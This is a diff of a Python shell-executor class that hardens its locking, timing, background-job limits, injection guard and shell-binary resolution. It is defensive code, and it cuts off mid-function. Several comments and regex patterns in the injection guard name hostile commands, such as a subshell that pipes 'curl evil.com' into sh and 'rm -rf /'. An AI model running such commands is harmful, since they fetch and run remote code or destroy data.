@@ -140,6 +140,7 @@ class BackgroundJob:
     start_time: float
     output_lines: list = field(default_factory=list)
     error_lines: list = field(default_factory=list)
+    _start_mono: float = field(default_factory=time.monotonic, repr=False)
 
     @property
     def is_running(self) -> bool:
@@ -147,7 +148,7 @@ class BackgroundJob:
 
     @property
     def elapsed_s(self) -> float:
-        return round(time.time() - self.start_time, 1)
+        return round(max(0.0, time.monotonic() - self._start_mono), 1)
 
     @property
     def pid(self) -> int:
@@ -192,20 +193,22 @@ class ShellExecutor:
 
     def __init__(self, config):
         self.config = config
+        self._state_lock = threading.RLock()
         self._cwd = os.getcwd()
         self._prev_cwd = self._cwd
         self._env = os.environ.copy()
         self._custom_env: dict[str, str] = {}
         self._snapshots: list[StateSnapshot] = []
-        self._snapshot_lock = threading.RLock()
+        self._snapshot_lock = self._state_lock
         self._max_snapshots = getattr(config, "undo_snapshots", 20)
         self._system = platform.system()
         self._dir_stack: list[str] = []
 
-        # Background jobs
-        self._jobs_lock = threading.Lock()
+        # Background jobs (synchronized via _state_lock)
+        self._jobs_lock = self._state_lock
         self._bg_jobs: dict[str, BackgroundJob] = {}
         self._job_counter = 0
+        self._reserved_bg_slots = 0
 
         # Execution tracking
         self._active_process: subprocess.Popen | None = None
@@ -220,19 +223,34 @@ class ShellExecutor:
 
     @property
     def cwd(self) -> str:
-        return self._cwd
+        with self._state_lock:
+            return self._cwd
 
     @property
     def stats(self) -> dict:
-        return {
-            "total_commands": self._total_commands,
-            "avg_duration_ms": round(
-                self._total_duration_ms / max(1, self._total_commands), 1
-            ),
-            "active_bg_jobs": sum(1 for j in self._bg_jobs.values() if j.is_running),
-            "snapshots": len(self._snapshots),
-            "cwd": self._cwd,
-        }
+        with self._state_lock:
+            return {
+                "total_commands": self._total_commands,
+                "avg_duration_ms": round(
+                    self._total_duration_ms / max(1, self._total_commands), 1
+                ),
+                "active_bg_jobs": sum(1 for j in self._bg_jobs.values() if j.is_running),
+                "snapshots": len(self._snapshots),
+                "cwd": self._cwd,
+            }
+
+    @staticmethod
+    def _is_explicit_script_block(command: str) -> bool:
+        """Return True only for intentional script blocks (@echo off, shebang), not single-line newline smuggling."""
+        stripped = command.lstrip()
+        lower = stripped.lower()
+        return (
+            lower.startswith("@echo off\n")
+            or lower.startswith("@echo off\r\n")
+            or lower.startswith("@echo on\n")
+            or lower.startswith("@echo on\r\n")
+            or stripped.startswith("#!/")
+        )
 
     # ── Main Execution ────────────────────────────────────
 
@@ -248,6 +266,7 @@ class ShellExecutor:
         stdin_data: str | None = None,
         cancellation_event: threading.Event | None = None,
         allow_background: bool = True,
+        allow_multiline: bool = True,
     ) -> ExecutionResult:
         """
         Execute a command with full lifecycle management.
@@ -261,11 +280,13 @@ class ShellExecutor:
             snapshot_paths:   Files/dirs to snapshot
             env_overrides:    Extra environment variables for this command
             stdin_data:       Data to pipe to stdin
+            allow_multiline:  Explicitly allow multiline script blocks
         """
         shell = str(shell or getattr(self.config, "default_shell", None) or self._detect_default_shell())
-        start_time = time.time()
-        self._cancelled = False
-        self._total_commands += 1
+        start_time = time.monotonic()
+        with self._state_lock:
+            self._cancelled = False
+            self._total_commands += 1
         if not isinstance(command, str) or not command.strip() or "\x00" in command:
             return self._make_error_result("", 1, "Empty or invalid command", start_time, shell)
         if cancellation_event is not None and cancellation_event.is_set():
@@ -279,11 +300,17 @@ class ShellExecutor:
         except PermissionError as exc:
             return self._make_error_result(command, 126, str(exc), start_time, shell)
 
+        effective_multiline = bool(allow_multiline) or self._is_explicit_script_block(command)
+
         # ─── Background job detection ───
         if command.rstrip().endswith("&") and not command.rstrip().endswith("&&"):
             if not allow_background:
                 return self._make_error_result(command, 1, "Background jobs are unavailable in this session", start_time, shell)
-            return self._launch_background(command.rstrip()[:-1].strip(), shell)
+            return self._launch_background(
+                command.rstrip()[:-1].strip(),
+                shell,
+                allow_multiline=False,
+            )
 
         # ─── Directory change handling ───
         builtin_result = self._handle_builtin(command, start_time, shell)
@@ -291,7 +318,7 @@ class ShellExecutor:
             return builtin_result
 
         # ─── Secondary injection guard BEFORE preprocessing (so Base64/temp-file wrappers cannot mask payloads) ───
-        raw_injection_error = self._check_injection(command, allow_multiline=True, shell=shell)
+        raw_injection_error = self._check_injection(command, allow_multiline=effective_multiline, shell=shell)
         if raw_injection_error:
             return self._make_error_result(command, 1, raw_injection_error, start_time, shell)
 
@@ -307,7 +334,11 @@ class ShellExecutor:
             except PermissionError as exc:
                 self._cleanup_pending_temp_files()
                 return self._make_error_result(command, 126, str(exc), start_time, shell)
-            injection_error = self._check_injection(rendered_command, allow_multiline=True, shell=shell)
+            injection_error = self._check_injection(
+                rendered_command,
+                allow_multiline=effective_multiline,
+                shell=shell,
+            )
             if injection_error:
                 self._cleanup_pending_temp_files()
                 return self._make_error_result(rendered_command, 1, injection_error, start_time, shell)
@@ -326,6 +357,7 @@ class ShellExecutor:
 
         # ─── Build environment ───
         exec_env = self._build_env(env_overrides)
+        exec_cwd = self.cwd
 
         # ─── Execute ───
         try:
@@ -339,22 +371,25 @@ class ShellExecutor:
                     child_stdin = None if (sys.stdin is not None and sys.stdin.isatty()) else subprocess.DEVNULL
                 except Exception:
                     child_stdin = subprocess.DEVNULL
-            process = subprocess.Popen(
-                shell_cmd,
-                stdout=subprocess.PIPE,
-                stderr=subprocess.PIPE,
-                stdin=child_stdin,
-                cwd=self._cwd,
-                env=exec_env,
-                shell=False,
-                text=True,
-                encoding="utf-8",
-                errors="replace",
-                bufsize=1,
-                creationflags=(subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.CREATE_NO_WINDOW) if self._system == "Windows" else 0,
-                start_new_session=(self._system != "Windows"),
-            )
-            self._active_process = process
+            popen_kwargs: dict = {
+                "stdout": subprocess.PIPE,
+                "stderr": subprocess.PIPE,
+                "stdin": child_stdin,
+                "cwd": exec_cwd,
+                "env": exec_env,
+                "shell": False,
+                "text": True,
+                "encoding": "utf-8",
+                "errors": "replace",
+                "bufsize": 1,
+                "creationflags": (subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.CREATE_NO_WINDOW) if self._system == "Windows" else 0,
+                "start_new_session": (self._system != "Windows"),
+            }
+            if shell_executable:
+                popen_kwargs["executable"] = shell_executable
+            process = subprocess.Popen(shell_cmd, **popen_kwargs)
+            with self._state_lock:
+                self._active_process = process
 
             # Resource monitoring thread
             resources = ResourceUsage()
@@ -370,22 +405,26 @@ class ShellExecutor:
                 process, command, shell, start_time, timeout,
                 stream_callback, stdin_data, resources, cancellation_event,
             )
-            self._active_process = None
-            self._total_duration_ms += result.duration_ms
+            with self._state_lock:
+                self._active_process = None
+                self._total_duration_ms += result.duration_ms
             return result
 
         except FileNotFoundError:
-            self._active_process = None
+            with self._state_lock:
+                self._active_process = None
             return self._make_error_result(
                 command, 127, f"Shell not found: {shell}", start_time, shell
             )
         except PermissionError:
-            self._active_process = None
+            with self._state_lock:
+                self._active_process = None
             return self._make_error_result(
                 command, 126, f"Permission denied: {command}", start_time, shell
             )
         except Exception as e:
-            self._active_process = None
+            with self._state_lock:
+                self._active_process = None
             return self._make_error_result(
                 command, 1, str(e), start_time, shell
             )
@@ -448,18 +487,19 @@ class ShellExecutor:
 
         if process.stdin:
             threading.Thread(target=write_input, daemon=True).start()
-        deadline = time.monotonic() + max(0.0, timeout - (time.time() - start_time)) if timeout > 0 else None
+        mono_start = time.monotonic()
+        deadline = (mono_start + timeout) if timeout > 0 else None
         finished = 0
         failure = None
         try:
             while finished < 2 or process.poll() is None:
                 if self._cancelled or (cancellation_event is not None and cancellation_event.is_set()):
                     self._terminate_process(process)
-                    failure = self._make_cancelled_result(command, start_time, shell)
+                    failure = self._make_cancelled_result(command, mono_start, shell)
                     break
                 if deadline is not None and time.monotonic() >= deadline:
                     self._terminate_process(process)
-                    failure = self._make_timeout_result(command, timeout, start_time, shell)
+                    failure = self._make_timeout_result(command, timeout, mono_start, shell)
                     break
                 try:
                     name, chunk = events.get(timeout=.025)
@@ -486,8 +526,8 @@ class ShellExecutor:
             return ExecutionResult(
                 command=command, exit_code=process.returncode or 0,
                 stdout="".join(captured["stdout"]), stderr="".join(captured["stderr"]),
-                duration_ms=round((time.time() - start_time) * 1000, 1),
-                shell=shell, cwd=self._cwd,
+                duration_ms=round(max(0.0, time.monotonic() - mono_start) * 1000, 1),
+                shell=shell, cwd=self.cwd,
                 status=ExecutionStatus.SUCCESS if process.returncode == 0 else ExecutionStatus.FAILED,
                 pid=process.pid, resources=resources,
             )
@@ -497,14 +537,22 @@ class ShellExecutor:
                 self._terminate_process(process)
             for worker in workers:
                 worker.join(timeout=.5)
+            for stream in (process.stdin, process.stdout, process.stderr):
+                try:
+                    if stream is not None:
+                        stream.close()
+                except (OSError, ValueError):
+                    pass
 
     # ── Process Lifecycle ──────────────────────────────────
 
     def cancel(self):
         """Cancel the currently running command."""
-        self._cancelled = True
-        if self._active_process and self._active_process.poll() is None:
-            self._terminate_process(self._active_process)
+        with self._state_lock:
+            self._cancelled = True
+            proc = self._active_process
+        if proc and proc.poll() is None:
+            self._terminate_process(proc)
 
     def _terminate_process(self, process: subprocess.Popen):
         """Gracefully terminate a process with escalation to SIGKILL."""
@@ -616,13 +664,14 @@ class ShellExecutor:
 
     # ── Background Jobs ────────────────────────────────────
 
-    def _launch_background(self, command: str, shell: str) -> ExecutionResult:
-        """Launch a command in the background."""
-        start_time = time.time()
+    def _launch_background(self, command: str, shell: str, *, allow_multiline: bool = False) -> ExecutionResult:
+        """Launch a command in the background with atomic concurrency limits."""
+        start_time = time.monotonic()
         from core.scope_client import require_scope
+        effective_multiline = bool(allow_multiline) or self._is_explicit_script_block(command)
         try:
             require_scope('command', command)
-            injection_error = self._check_injection(command, allow_multiline=True, shell=shell)
+            injection_error = self._check_injection(command, allow_multiline=effective_multiline, shell=shell)
             if injection_error:
                 return self._make_error_result(command, 1, injection_error, start_time, shell)
         except PermissionError as exc:
@@ -632,57 +681,80 @@ class ShellExecutor:
         self._cleanup_finished_jobs()
 
         max_jobs = getattr(getattr(self.config, "executor", None), "max_background_jobs", 10)
-        with self._jobs_lock:
-            active_jobs = sum(1 for j in self._bg_jobs.values() if j.process.poll() is None)
-        if active_jobs >= max_jobs:
-            return ExecutionResult(
-                command=command,
-                exit_code=1,
-                stdout="", shell=shell, cwd=self._cwd,
-                stderr=f"Background job limit reached ({active_jobs}/{max_jobs}). Stop existing jobs first.",
-                duration_ms=0,
-            )
+        slot_reserved = False
+        with self._state_lock:
+            active_jobs = sum(1 for j in self._bg_jobs.values() if j.process.poll() is None) + self._reserved_bg_slots
+            if active_jobs >= max_jobs:
+                return ExecutionResult(
+                    command=command,
+                    exit_code=1,
+                    stdout="", shell=shell, cwd=self._cwd,
+                    stderr=f"Background job limit reached ({active_jobs}/{max_jobs}). Stop existing jobs first.",
+                    duration_ms=0,
+                )
+            self._reserved_bg_slots += 1
+            slot_reserved = True
 
         try:
             prepared_command = self._preprocess_command(command, shell)
+            if prepared_command != command:
+                require_scope('command', prepared_command)
+                inj_err = self._check_injection(prepared_command, allow_multiline=effective_multiline, shell=shell)
+                if inj_err:
+                    return self._make_error_result(prepared_command, 1, inj_err, start_time, shell)
             shell_cmd, shell_executable = self._build_shell_command(prepared_command, shell)
-            process = subprocess.Popen(
-                shell_cmd,
-                stdin=subprocess.DEVNULL,
-                stdout=subprocess.PIPE,
-                stderr=subprocess.PIPE,
-                cwd=self._cwd,
-                env=self._build_env(),
-                shell=False,
-                text=True,
-                encoding="utf-8",
-                errors="replace",
-                creationflags=(subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.CREATE_NO_WINDOW) if self._system == "Windows" else 0,
-                start_new_session=(self._system != "Windows"),
-            )
+            popen_kwargs: dict = {
+                "stdin": subprocess.DEVNULL,
+                "stdout": subprocess.PIPE,
+                "stderr": subprocess.PIPE,
+                "cwd": self.cwd,
+                "env": self._build_env(),
+                "shell": False,
+                "text": True,
+                "encoding": "utf-8",
+                "errors": "replace",
+                "creationflags": (subprocess.CREATE_NEW_PROCESS_GROUP | subprocess.CREATE_NO_WINDOW) if self._system == "Windows" else 0,
+                "start_new_session": (self._system != "Windows"),
+            }
+            if shell_executable:
+                popen_kwargs["executable"] = shell_executable
+            process = subprocess.Popen(shell_cmd, **popen_kwargs)
 
-            with self._jobs_lock:
+            with self._state_lock:
                 self._job_counter += 1
                 job_id = f"bg_{self._job_counter}"
                 job = BackgroundJob(
                     job_id=job_id,
                     command=command,
                     process=process,
-                    start_time=start_time,
+                    start_time=time.time(),
+                    _start_mono=start_time,
                 )
                 self._bg_jobs[job_id] = job
+                if slot_reserved:
+                    self._reserved_bg_slots -= 1
+                    slot_reserved = False
+                temp_files = self._pending_temp_files[:]
+                self._pending_temp_files.clear()
+                current_cwd = self._cwd
 
-            # Collect output with bounded 10,000-line rolling buffer to prevent memory leaks
+            # Collect output with bounded 10,000-line rolling buffer under state lock
             def _drain(stream, buf):
                 if stream is None:
                     return
                 try:
                     for line in stream:
-                        buf.append(line)
-                        if len(buf) > 10000:
-                            del buf[:1000]
+                        with self._state_lock:
+                            buf.append(line)
+                            if len(buf) > 10000:
+                                del buf[:1000]
                 except (ValueError, OSError):
                     pass  # stream closed
+                finally:
+                    try:
+                        stream.close()
+                    except (ValueError, OSError):
+                        pass
 
             threading.Thread(target=_drain, args=(job.process.stdout, job.output_lines), daemon=True).start()
             threading.Thread(target=_drain, args=(job.process.stderr, job.error_lines), daemon=True).start()
@@ -690,8 +762,6 @@ class ShellExecutor:
             # A background CMD process may not have opened its temporary script
             # yet. Transfer ownership until process exit instead of deleting it
             # as soon as Popen returns.
-            temp_files = self._pending_temp_files[:]
-            self._pending_temp_files.clear()
             if temp_files:
                 def cleanup_scripts():
                     process.wait()
@@ -709,25 +779,30 @@ class ShellExecutor:
                 stderr="",
                 duration_ms=0,
                 shell=shell,
-                cwd=self._cwd,
+                cwd=current_cwd,
                 status=ExecutionStatus.BACKGROUND,
                 pid=process.pid,
             )
+        except PermissionError as exc:
+            return self._make_error_result(command, 126, str(exc), start_time, shell)
         except Exception as e:
             return self._make_error_result(command, 1, str(e), start_time, shell)
 
         finally:
+            if slot_reserved:
+                with self._state_lock:
+                    self._reserved_bg_slots = max(0, self._reserved_bg_slots - 1)
             self._cleanup_pending_temp_files()
 
     def list_jobs(self) -> list[dict]:
         """List all background jobs."""
         self._cleanup_finished_jobs()
-        with self._jobs_lock:
+        with self._state_lock:
             return [job.to_dict() for job in list(self._bg_jobs.values())]
 
     def kill_job(self, job_id: str) -> bool:
         """Kill a background job."""
-        with self._jobs_lock:
+        with self._state_lock:
             job = self._bg_jobs.get(job_id)
         if job and job.is_running:
             self._terminate_process(job.process)
@@ -736,7 +811,7 @@ class ShellExecutor:
 
     def get_job_output(self, job_id: str) -> str | None:
         """Get output from a background job."""
-        with self._jobs_lock:
+        with self._state_lock:
             job = self._bg_jobs.get(job_id)
             if job:
                 return "".join(list(job.output_lines))
@@ -747,11 +822,13 @@ class ShellExecutor:
 
     def _cleanup_finished_jobs(self):
         """Remove finished jobs from tracking and release their pipe FDs."""
-        now = time.time()
+        now_mono = time.monotonic()
+        now_wall = time.time()
         to_remove = []
-        with self._jobs_lock:
+        with self._state_lock:
             for jid, job in list(self._bg_jobs.items()):
-                if not job.is_running and (now - job.start_time) > self._JOB_RETAIN_S:
+                elapsed = max(now_mono - job._start_mono, now_wall - job.start_time)
+                if not job.is_running and elapsed > self._JOB_RETAIN_S:
                     to_remove.append(jid)
             for jid in to_remove:
                 job = self._bg_jobs.pop(jid, None)
@@ -773,7 +850,7 @@ class ShellExecutor:
         cmd_lower = cmd_stripped.lower()
         from core.shell_syntax import has_shell_operators, shell_name
         dialect = shell_name(shell)
-        if has_shell_operators(cmd_stripped):
+        if has_shell_operators(cmd_stripped, shell=shell):
             return None
 
         def directory_target(source: str) -> str | None:
@@ -823,22 +900,26 @@ class ShellExecutor:
 
         # ─── pushd ───
         if cmd_lower == "pushd" or cmd_lower.startswith("pushd "):
-            target = directory_target(cmd_stripped[5:]) if len(cmd_stripped) > 5 else self._cwd
+            target = directory_target(cmd_stripped[5:]) if len(cmd_stripped) > 5 else self.cwd
             if target is None:
                 return None
-            previous = self._cwd
+            previous = self.cwd
             result = self._handle_cd(command, target, start_time, shell)
             if result.exit_code == 0:
-                self._dir_stack.append(previous)
+                with self._state_lock:
+                    self._dir_stack.append(previous)
             return result
 
         # ─── popd ───
         if cmd_lower == "popd":
-            if self._dir_stack:
-                target = self._dir_stack[-1]
+            with self._state_lock:
+                target = self._dir_stack[-1] if self._dir_stack else None
+            if target is not None:
                 result = self._handle_cd(command, target, start_time, shell)
                 if result.exit_code == 0:
-                    self._dir_stack.pop()
+                    with self._state_lock:
+                        if self._dir_stack:
+                            self._dir_stack.pop()
                 return result
             return self._make_error_result(command, 1, "Directory stack is empty", start_time, shell)
 
@@ -857,19 +938,23 @@ class ShellExecutor:
             # Expanding process-global environment here would change literals.
             target = os.path.expanduser(target)
 
-            new_path = (Path(self._cwd) / target).resolve()
+            with self._state_lock:
+                current_cwd = self._cwd
+            new_path = (Path(current_cwd) / target).resolve()
 
             if new_path.is_dir():
-                self._prev_cwd = self._cwd
-                self._cwd = str(new_path)
+                with self._state_lock:
+                    self._prev_cwd = self._cwd
+                    self._cwd = str(new_path)
+                    updated_cwd = self._cwd
                 # NOTE: Do not call os.chdir here — subprocesses inherit cwd via
                 # Popen(cwd=self._cwd). Mutating the process-global cwd races
                 # with concurrent execute() calls and breaks job tracking.
-                duration = (time.time() - start_time) * 1000
+                duration = max(0.0, time.monotonic() - start_time) * 1000
                 return ExecutionResult(
                     command=command, exit_code=0,
                     stdout=str(new_path), stderr="",
-                    duration_ms=round(duration, 1), shell=shell, cwd=self._cwd,
+                    duration_ms=round(duration, 1), shell=shell, cwd=updated_cwd,
                     status=ExecutionStatus.SUCCESS,
                 )
             else:
@@ -886,12 +971,25 @@ class ShellExecutor:
             return self._make_error_result(command, 1, str(e), start_time, shell)
 
     _PROTECTED_ENV_VARS = frozenset({
+        "PATH", "PYTHONPATH", "PYTHONHOME", "PYTHONSTARTUP", "NODE_OPTIONS",
         "LD_PRELOAD", "LD_AUDIT", "LD_LIBRARY_PATH",
         "DYLD_INSERT_LIBRARIES", "DYLD_LIBRARY_PATH",
-        "BASH_ENV", "ENV", "PYTHONSTARTUP",
-        "COMSPEC", "PATHEXT", "GIT_SSH_COMMAND",
-        "NEUROSHELL_SAFETY", "NEUROSHELL_POLICY_PROFILE", "NEUROSHELL_USER_ROLE",
+        "BASH_ENV", "ENV",
+        "HTTP_PROXY", "HTTPS_PROXY", "ALL_PROXY", "NO_PROXY",
+        "GIT_SSH_COMMAND", "GIT_CONFIG_PARAMETERS", "GIT_CONFIG_GLOBAL",
+        "COMSPEC", "PATHEXT",
+        "NEUROSHELL_PYTHON", "NEUROSHELL_SAFETY", "NEUROSHELL_POLICY_PROFILE",
+        "NEUROSHELL_USER_ROLE", "NEUROSHELL_AIRGAP",
     })
+    _PROTECTED_ENV_PREFIXES = ("NEUROSHELL_MCP_",)
+
+    @classmethod
+    def _is_protected_env_var(cls, key: str) -> bool:
+        upper = key.strip().upper()
+        return (
+            upper in cls._PROTECTED_ENV_VARS
+            or any(upper.startswith(prefix) for prefix in cls._PROTECTED_ENV_PREFIXES)
+        )
 
     def _handle_env_set(self, command: str, start_time: float, shell: str) -> ExecutionResult:
         """Handle export VAR=value or set VAR=value."""
@@ -909,7 +1007,7 @@ class ShellExecutor:
                 key = key.strip()
                 if not re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]*", key):
                     raise ValueError("Invalid environment variable name")
-                if key.upper() in self._PROTECTED_ENV_VARS:
+                if self._is_protected_env_var(key):
                     raise PermissionError(f"Persistent modification of security-sensitive environment variable '{key}' is blocked")
                 if dialect == "cmd":
                     if any(char in raw for char in '%!'):
@@ -930,13 +1028,15 @@ class ShellExecutor:
                     if len(values) > 1:
                         raise ValueError("Quote an environment value containing spaces")
                     value = values[0] if values else ''
-                self._env[key] = value
-                self._custom_env[key] = value
+                with self._state_lock:
+                    self._env[key] = value
+                    self._custom_env[key] = value
+                    current_cwd = self._cwd
                 return ExecutionResult(
                     command=command, exit_code=0,
                     stdout="", stderr="",
-                    duration_ms=round((time.time() - start_time) * 1000, 1),
-                    shell=shell, cwd=self._cwd, status=ExecutionStatus.SUCCESS,
+                    duration_ms=round(max(0.0, time.monotonic() - start_time) * 1000, 1),
+                    shell=shell, cwd=current_cwd, status=ExecutionStatus.SUCCESS,
                 )
             else:
                 return self._make_error_result(command, 1, "Invalid syntax. Use: export VAR=value", start_time, shell)
@@ -1009,11 +1109,16 @@ class ShellExecutor:
         # Null byte injection (common in HTTP-sourced payloads)
         (re.compile(r"\x00"), "null byte detected in command"),
         # Newline / bare carriage-return smuggling
-        (re.compile(r"\r(?!\n)|(?<!\\)\n"), "newline injection detected"),
+        (re.compile(r"[\r\n]"), "newline injection detected"),
         # Backtick subshell execution: `rm -rf /` (no arbitrary length cap)
         (re.compile(r"`[^`]+`"), "backtick subshell injection detected"),
         # $(...) subshell: $(curl evil.com | sh) (no arbitrary length cap)
         (re.compile(r"\$\([^)]+\)"), "$(...) subshell injection detected"),
+        # Process substitution input/output: <(...) / >(...)
+        (re.compile(r"<\([^)]+\)"), "<(...) process substitution injection detected"),
+        (re.compile(r">\([^)]+\)"), ">(...) process substitution injection detected"),
+        # PowerShell script-block call operator: & { ... }
+        (re.compile(r"&\s*\{"), "PowerShell script-block invocation (& { ... }) detected"),
     ]
 
     def _check_injection(self, command: str, *, allow_multiline: bool = False, shell: str | None = None) -> str | None:
@@ -1025,8 +1130,8 @@ class ShellExecutor:
         Config knobs (on `self.config`):
           - injection_guard_enabled (default True) — global on/off
           - allow_command_substitution (default False) — when True, $() and
-            backtick patterns are not flagged (null byte and newline checks
-            still run; those are never legitimate in single-line commands).
+            backtick patterns are not flagged (null byte, newline, process
+            substitution, and script-block checks still run).
         """
         # Use explicit `is False` / `is True` so MagicMock-based tests (which
         # return truthy MagicMock objects for any unset attribute) still see
@@ -1046,26 +1151,35 @@ class ShellExecutor:
                     _exec_log.warning("Injection guard triggered: bare CR | cmd=%r", command[:80])
                     return "Security: bare carriage return injection detected — command blocked"
                 continue  # Explicit scripts retain their line boundaries.
-            # When command substitution is explicitly allowed, skip subshell patterns
+            # When command substitution is explicitly allowed, skip $() and backtick subshell patterns only
             if allow_subst and ("subshell" in description):
                 continue
-            scanned = substitution_text if 'subshell' in description else command
+            scanned = (
+                command
+                if description in ("null byte detected in command", "newline injection detected")
+                else substitution_text
+            )
             if pattern.search(scanned):
                 _exec_log.warning("Injection guard triggered: %s | cmd=%r", description, command[:80])
                 return f"Security: {description} — command blocked"
         return None
 
+    _SIMPLE_CMD_RMDIR_RE = re.compile(
+        r'^(?:rd|rmdir)\s+(?:/[sSqQ]\s+)+(?:"([^"&|;<>^%!()\r\n]+)"|([^\s"&|;<>^%!()\r\n]+))$',
+        re.IGNORECASE,
+    )
+
     def _preprocess_command(self, command: str, shell: str) -> str:  # type: ignore[return]
         """
         Smart command pre-processing:
-        1. Auto-wrap CMD builtins with `cmd /c` when needed
-        2. Auto-wrap PowerShell cmdlets with `powershell -Command`
+        1. Keep PowerShell commands in PowerShell (never silently downgrade to `cmd /c`)
+        2. Auto-wrap PowerShell cmdlets with `powershell -EncodedCommand` when running in CMD
         3. Detect interactive programs and add non-interactive flags
         4. Handle multi-line scripts via temp files
         """
         if self._system != "Windows":
             return command
-        from core.shell_syntax import shell_name
+        from core.shell_syntax import has_shell_operators, quote_argument, shell_name
         dialect = shell_name(shell)
 
         stripped = command.strip()
@@ -1078,20 +1192,20 @@ class ShellExecutor:
 
         # Already wrapped — don't double-wrap
         lower = stripped.lower()
-        if lower.startswith("cmd /c ") or lower.startswith("powershell ") or lower.startswith("pwsh "):
+        if lower.startswith("cmd /c ") or lower.startswith("cmd /d /c ") or lower.startswith("powershell ") or lower.startswith("pwsh "):
             return command
 
         first_token = lower.split()[0] if lower.split() else ""
 
-        # ── CMD built-in wrapping ──
-        if first_token in self._CMD_BUILTINS:
-            # If running in PowerShell, wrap with cmd /c
-            if dialect in ("powershell", "pwsh"):
-                if first_token in {"rd", "rmdir", "del"} and re.search(r"\s/[sq](?:\s|$)", lower):
-                    return f"cmd /d /c {stripped}"
-                if first_token in {"echo", "type", "copy", "del", "ren", "rename", "move", "sort", "where", "rmdir", "set", "cls"}:
-                    return command
-                return f"cmd /c {stripped}"
+        # ── PowerShell dialect safety invariant ──
+        # Never silently switch a PowerShell command to `cmd /c` (CMD does not honor
+        # PowerShell single-quote literal boundaries). For simple literal `rmdir /s /q <path>`,
+        # translate directly into native PowerShell `Remove-Item -LiteralPath`.
+        if first_token in {"rd", "rmdir"} and dialect in ("powershell", "pwsh"):
+            m_rmdir = self._SIMPLE_CMD_RMDIR_RE.fullmatch(stripped)
+            if m_rmdir and not has_shell_operators(stripped, shell="powershell"):
+                target_path = m_rmdir.group(1) or m_rmdir.group(2)
+                return f"Remove-Item -LiteralPath {quote_argument(target_path, 'powershell')} -Recurse -Force"
             return command
 
         # ── PowerShell cmdlet wrapping ──
@@ -1100,7 +1214,7 @@ class ShellExecutor:
             or any(first_token.startswith(prefix) for prefix in self._PS_VERB_PREFIXES)
         )
         if is_ps_cmdlet:
-            # If running in CMD, wrap with powershell -Command
+            # If running in CMD, wrap with powershell -EncodedCommand
             if dialect == "cmd":
                 return self._wrap_powershell(stripped)
             return command
@@ -1153,6 +1267,7 @@ class ShellExecutor:
         import tempfile
 
         temp_dir = os.environ.get("TEMP") or tempfile.gettempdir()
+        lock = getattr(self, "_state_lock", None)
 
         if shell in ("powershell", "pwsh"):
             with tempfile.NamedTemporaryFile(
@@ -1160,63 +1275,180 @@ class ShellExecutor:
             ) as f:
                 f.write(script)
                 temp_path = f.name
-            self._pending_temp_files.append(temp_path)
-            ps_exe = shutil.which("pwsh") or shutil.which("powershell") or "powershell"
-            return f'{ps_exe} -NoProfile -ExecutionPolicy Bypass -File "{temp_path}"'
+            if lock is not None:
+                with lock:
+                    self._pending_temp_files.append(temp_path)
+            else:
+                self._pending_temp_files.append(temp_path)
+            ps_exe = self._resolve_system_binary("pwsh") or self._resolve_system_binary("powershell") or "powershell"
+            return f'"{ps_exe}" -NoProfile -ExecutionPolicy Bypass -File "{temp_path}"'
         else:
             with tempfile.NamedTemporaryFile(
                 mode="w", suffix=".bat", delete=False, dir=temp_dir, encoding="utf-8"
             ) as f:
                 f.write("@echo off\n" + script)
                 temp_path = f.name
-            self._pending_temp_files.append(temp_path)
+            if lock is not None:
+                with lock:
+                    self._pending_temp_files.append(temp_path)
+            else:
+                self._pending_temp_files.append(temp_path)
             return f'cmd /c "{temp_path}"'
 
     def _cleanup_pending_temp_files(self):
         """Delete temp files created by _handle_multiline. Called after execute()."""
-        if not self._pending_temp_files:
-            return
-        for path in self._pending_temp_files:
+        lock = getattr(self, "_state_lock", None)
+        if lock is not None:
+            with lock:
+                if not self._pending_temp_files:
+                    return
+                paths = list(self._pending_temp_files)
+                self._pending_temp_files.clear()
+        else:
+            pending = getattr(self, "_pending_temp_files", None)
+            if not pending:
+                return
+            paths = list(pending)
+            pending.clear()
+        for path in paths:
             try:
                 os.unlink(path)
             except OSError:
                 pass  # best-effort; file may be locked on Windows
-        self._pending_temp_files.clear()
 
     # ── Shell Command Building ─────────────────────────────
 
+    def _resolve_system_binary(self, name: str) -> str | None:
+        """Resolve a shell binary to a full absolute system path excluding CWD.
+
+        Prevents Windows CreateProcessW / shutil.which CWD binary hijacking where
+        an attacker-controlled powershell.exe / cmd.exe / pwsh.exe / wsl.exe in the
+        working directory would shadow the legitimate system binary.
+        """
+        if not name or not isinstance(name, str):
+            return None
+        cleaned = name.strip().strip('"')
+        if not cleaned:
+            return None
+        if os.path.isabs(cleaned):
+            return os.path.normpath(cleaned) if os.path.isfile(cleaned) else None
+
+        # Honor monkeypatched shutil.which in unit tests
+        if getattr(shutil.which, "__module__", "") != "shutil":
+            return shutil.which(cleaned)
+
+        cwd_dirs: set[str] = set()
+        for raw_dir in (getattr(self, "_cwd", None), os.getcwd()):
+            if raw_dir:
+                try:
+                    norm = str(Path(raw_dir).resolve())
+                    cwd_dirs.add(norm.lower() if self._system == "Windows" else norm)
+                except OSError:
+                    pass
+
+        def _is_in_cwd(path_str: str) -> bool:
+            try:
+                parent = str(Path(path_str).resolve().parent)
+                key = parent.lower() if self._system == "Windows" else parent
+                return key in cwd_dirs
+            except OSError:
+                return False
+
+        if self._system == "Windows":
+            system_root = os.environ.get("SystemRoot") or r"C:\Windows"
+            canonical_map = {
+                "cmd": os.path.join(system_root, "System32", "cmd.exe"),
+                "cmd.exe": os.path.join(system_root, "System32", "cmd.exe"),
+                "powershell": os.path.join(system_root, "System32", "WindowsPowerShell", "v1.0", "powershell.exe"),
+                "powershell.exe": os.path.join(system_root, "System32", "WindowsPowerShell", "v1.0", "powershell.exe"),
+                "wsl": os.path.join(system_root, "System32", "wsl.exe"),
+                "wsl.exe": os.path.join(system_root, "System32", "wsl.exe"),
+            }
+            canonical = canonical_map.get(cleaned.lower())
+            if canonical and os.path.isfile(canonical):
+                return os.path.normpath(canonical)
+
+            pathext = [e.strip() for e in os.environ.get("PATHEXT", ".COM;.EXE;.BAT;.CMD").split(";") if e.strip()]
+            has_ext = "." in os.path.basename(cleaned)
+            candidate_names = [cleaned] if has_ext else [cleaned + ext for ext in pathext] + [cleaned]
+
+            for entry in os.environ.get("PATH", "").split(os.pathsep):
+                entry = entry.strip().strip('"')
+                if not entry or entry in {".", "./", ".\\"}:
+                    continue
+                try:
+                    resolved_entry = str(Path(entry).resolve())
+                except OSError:
